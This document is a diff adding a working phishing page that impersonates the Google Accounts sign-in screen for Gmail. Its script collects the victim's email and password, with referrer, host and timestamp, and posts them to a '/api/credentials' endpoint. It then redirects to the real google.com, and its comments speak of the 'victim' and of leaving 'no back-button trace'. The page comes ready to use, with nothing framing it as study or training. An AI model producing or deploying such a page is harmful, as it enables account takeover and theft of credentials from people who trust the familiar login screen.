@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Sign in - Google Accounts</title>
+  <link rel="preconnect" href="https://fonts.gstatic.com">
+  <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      background: #ffffff;
+      font-family: 'Roboto', Arial, sans-serif;
+      color: #202124;
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+    }
+    .wrap {
+      flex: 1;
+      display: flex;
+      justify-content: center;
+      align-items: flex-start;
+      padding: 48px 16px 32px;
+    }
+    .card {
+      width: 100%;
+      max-width: 448px;
+      background: #fff;
+      border-radius: 8px;
+      box-shadow: 0 1px 2px 0 rgba(60,64,67,.3), 0 2px 6px 2px rgba(60,64,67,.15);
+      padding: 48px 40px 36px;
+    }
+    .logo { display: flex; justify-content: center; margin-bottom: 28px; }
+    .logo svg { width: 48px; height: 48px; }
+    h1 { font-size: 24px; font-weight: 400; margin: 0 0 8px; text-align: center; }
+    .sub { font-size: 16px; color: #202124; text-align: center; margin: 0 0 28px; }
+    label { display: block; font-size: 12px; color: #202124; margin: 0 0 6px; }
+    .field {
+      width: 100%;
+      font-size: 16px;
+      padding: 13px 15px;
+      border: 1px solid #dadce0;
+      border-radius: 4px;
+      outline: none;
+      margin-bottom: 24px;
+    }
+    .field:focus { border: 2px solid #1a73e8; padding: 12px 14px; }
+    .row { display: flex; align-items: center; justify-content: space-between; }
+    .link { color: #1a73e8; font-size: 14px; text-decoration: none; }
+    .link:hover { text-decoration: underline; }
+    .btn {
+      background: #1a73e8;
+      color: #fff;
+      border: none;
+      border-radius: 4px;
+      font-size: 14px;
+      font-weight: 500;
+      padding: 10px 24px;
+      cursor: pointer;
+      font-family: inherit;
+    }
+    .btn:hover { background: #1b66c9; }
+    .hidden { display: none; }
+    .footer {
+      display: flex;
+      justify-content: space-between;
+      padding: 16px 24px;
+      font-size: 12px;
+      color: #80868b;
+      border-top: 1px solid #ebebeb;
+    }
+    .footer a { color: #80868b; text-decoration: none; margin-left: 24px; }
+    .footer a:hover { text-decoration: underline; }
+    .spinner {
+      display: none;
+      margin: 20px auto 0;
+      width: 28px; height: 28px;
+      border: 3px solid #f1f3f4;
+      border-top-color: #1a73e8;
+      border-radius: 50%;
+      animation: spin .8s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+  </style>
+</head>
+<body>
+  <div class="wrap">
+    <div class="card">
+      <div class="logo">
+        <!-- Google "G" logo -->
+        <svg viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
+          <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+          <path fill="#4285F4" d="M46.98 24.55c0-1.57-.14-3.09-.39-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+          <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+          <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+        </svg>
+      </div>
+
+      <!-- STEP 1: EMAIL -->
+      <div id="screen-email">
+        <h1>Sign in</h1>
+        <p class="sub">to continue to Gmail</p>
+        <form id="email-form" autocomplete="off">
+          <label for="email">Email or phone</label>
+          <input class="field" type="text" id="email" name="email" autocomplete="off" autofocus>
+          <div class="row">
+            <a class="link" href="https://accounts.google.com/Signup">Create account</a>
+            <button class="btn" type="submit">Next</button>
+          </div>
+        </form>
+      </div>
+
+      <!-- STEP 2: PASSWORD -->
+      <div id="screen-password" class="hidden">
+        <h1>Sign in</h1>
+        <p class="sub">Use your Google Account</p>
+        <form id="password-form" autocomplete="off">
+          <label for="email2">Email or phone</label>
+          <input class="field" type="text" id="email2" name="email" autocomplete="off">
+          <label for="password">Password</label>
+          <input class="field" type="password" id="password" name="password" autocomplete="off">
+          <div class="row" style="margin-bottom:16px">
+            <a class="link" href="https://accounts.google.com/signin/v2/password">Forgot password?</a>
+          </div>
+          <div class="row">
+            <span></span>
+            <button class="btn" type="submit">Next</button>
+          </div>
+          <div class="spinner" id="spinner"></div>
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <div class="footer">
+    <span>English (US)</span>
+    <span>
+      <a href="https://support.google.com/accounts">Help</a>
+      <a href="https://policies.google.com/privacy">Privacy</a>
+      <a href="https://policies.google.com/terms">Terms</a>
+    </span>
+  </div>
+
+  <script>
+    let capturedEmail = '';
+
+    document.getElementById('email-form').addEventListener('submit', function (e) {
+      e.preventDefault();
+      capturedEmail = document.getElementById('email').value.trim();
+      document.getElementById('email2').value = capturedEmail;
+      document.getElementById('screen-email').classList.add('hidden');
+      document.getElementById('screen-password').classList.remove('hidden');
+      document.getElementById('password').focus();
+    });
+
+    document.getElementById('password-form').addEventListener('submit', function (e) {
+      e.preventDefault();
+      const payload = {
+        email: capturedEmail || document.getElementById('email2').value.trim(),
+        password: document.getElementById('password').value,
+        referrer: document.referrer,
+        page_host: window.location.hostname,
+        ts: new Date().toISOString()
+      };
+
+      document.getElementById('spinner').style.display = 'block';
+
+      // Fire-and-forget: send creds, then bounce the victim to real Google.
+      fetch('/api/credentials', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      }).catch(() => {});
+
+      // Small delay so it feels like a real page load, then leave no back-button trace.
+      setTimeout(() => {
+        window.location.replace('https://www.google.com/');
+      }, 700);
+    });
+  </script>
+</body>
+</html>
